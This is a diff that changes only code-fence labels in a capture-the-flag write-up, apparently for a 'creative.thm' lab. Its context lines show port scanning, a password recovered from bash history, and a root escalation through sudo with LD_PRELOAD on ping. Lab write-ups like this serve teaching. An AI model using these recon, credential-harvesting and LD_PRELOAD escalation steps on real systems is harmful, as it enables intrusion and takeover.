@@ -39,7 +39,7 @@ nmap -sVC -p- --min-rate 5000 $TARGET -oN service.txt
 ```
 
 **Relevant Output:**
-```
+```text
 22/tcp open  ssh   OpenSSH 8.2p1 Ubuntu 4ubuntu0.11
 80/tcp open  http  nginx 1.18.0 (Ubuntu)
           → Redirects to http://creative.thm (Virtual Hosting)
@@ -118,7 +118,7 @@ seq 1 65535 | xargs -P 100 -I{} bash -c '
 ```
 
 **Result:**
-```
+```text
 [OPEN] Port 1337
 <!DOCTYPE HTML PUBLIC "-//W3C//DTD HTML 4.01//EN"...>
 → Filesystem directory listing
@@ -185,7 +185,7 @@ cat ~/.bash_history
 
 The history reveals plaintext credentials:
 
-```
+```bash
 echo "saad:MyStrongestPasswordYet$4291" > creds.txt
 rm creds.txt   ← tried to delete them but history saved it
 ```
@@ -198,7 +198,7 @@ sudo -l
 ```
 
 **Critical Result:**
-```
+```text
 env_reset, env_keep+=LD_PRELOAD
 (root) NOPASSWD: /usr/bin/ping
 ```
@@ -216,7 +216,7 @@ Two dangerous configurations in `/etc/sudoers`:
 
 `LD_PRELOAD` allows loading a `.so` library before any other when executing a program. Normally, sudo strips it, but here it is explicitly kept (`env_keep`). When running ping as root, our library is loaded with root privileges before ping starts, granting us a shell.
 
-```
+```text
 saad (normal user)
      │
      └─► sudo LD_PRELOAD=shell.so /usr/bin/ping
